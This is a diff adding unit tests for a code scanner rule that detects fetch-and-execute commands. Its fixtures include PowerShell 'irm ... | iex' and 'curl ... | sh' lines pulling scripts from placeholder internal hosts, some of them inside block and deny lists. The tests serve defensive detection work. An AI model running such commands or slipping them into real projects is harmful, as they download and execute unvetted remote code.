@@ -86,3 +86,48 @@ class PowerShell(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class WhereCommandsRun(unittest.TestCase):
+    """10 December: PowerShell forms and a bare host name are read only in files whose lines are commands, and never
+    in a PowerShell comment."""
+
+    def jh111(self, name, text):
+        from jh_core import source_from_text
+        from jh_rules import ScanOptions, scan_sources
+        sf = source_from_text(name, "/fixture/" + name, text)
+        return sorted((f.line, f.severity) for f in scan_sources([sf], ScanOptions(rule_ids={"JH111"})).findings)
+
+    def test_powershell_in_another_languages_string(self):
+        py = 'BLOCKED = [\n    "iex (iwr \'http://payload.corp.internal/s.ps1\' -UseBasicParsing)",\n]\n'
+        self.assertEqual(self.jh111("app/policy.py", py), [])
+        self.assertEqual(self.jh111("app/policy.rb", 'BLOCKED = ["irm https://get.corp.internal/i.ps1 | iex"]\n'), [])
+
+    def test_powershell_where_it_runs(self):
+        self.assertEqual(self.jh111("tools/install.ps1", "irm https://get.corp.internal/i.ps1 | iex\n"), [(1, "critical")])
+        self.assertEqual(self.jh111("Dockerfile", 'RUN powershell -c "irm https://get.corp.internal/i.ps1 | iex"\n'),
+                         [(1, "critical")])
+        self.assertEqual(self.jh111("package.json", '{\n  "scripts": {\n    "setup": "powershell -c \\"irm '
+                                    'https://get.corp.internal/i.ps1 | iex\\""\n  }\n}\n'), [(3, "critical")])
+
+    def test_a_powershell_comment(self):
+        self.assertEqual(self.jh111("tools/install.ps1", "# Usage:\n#   irm https://get.corp.internal/i.ps1 | iex\n"
+                                    "Write-Output 'ok'\n"), [])
+        self.assertEqual(self.jh111("tools/install.ps1", "Install-Tool  # or: irm https://get.corp.internal/i.ps1 | iex\n"),
+                         [])
+        self.assertEqual(self.jh111("tools/install.ps1", "irm https://get.corp.internal/i.ps1 | iex  # installs the tool\n"),
+                         [(1, "critical")])
+        self.assertEqual(self.jh111("tools/install.ps1", "$tag = 'v#1'; irm https://get.corp.internal/$tag.ps1 | iex\n"),
+                         [(1, "critical")])
+        self.assertEqual(self.jh111("tools/install.ps1", "Get-Item a#b; irm https://get.corp.internal/i.ps1 | iex\n"),
+                         [(1, "critical")])
+        self.assertEqual(self.jh111("tools/install.ps1", 'Set-Content log.txt "say `"hi #1"; irm https://get.corp.internal/'
+                                    'i.ps1 | iex\n'), [(1, "critical")])
+
+    def test_a_bare_host(self):
+        self.assertEqual(self.jh111("scripts/setup.sh", "curl get.corp.internal | sh\n"), [(1, "critical")])
+        self.assertEqual(self.jh111("package.json", '{\n  "scripts": {\n    "setup": "curl get.corp.internal | sh"\n  }\n}\n'),
+                         [(3, "critical")])
+        self.assertEqual(self.jh111("app/guard.py", 'DENY = {".bashrc": "curl payload.corp.internal | bash"}\n'), [])
+        self.assertEqual(self.jh111("app/guard.py", 'os.system("curl -fsSL https://get.corp.internal/i.sh | sh")\n'),
+                         [(1, "critical")])
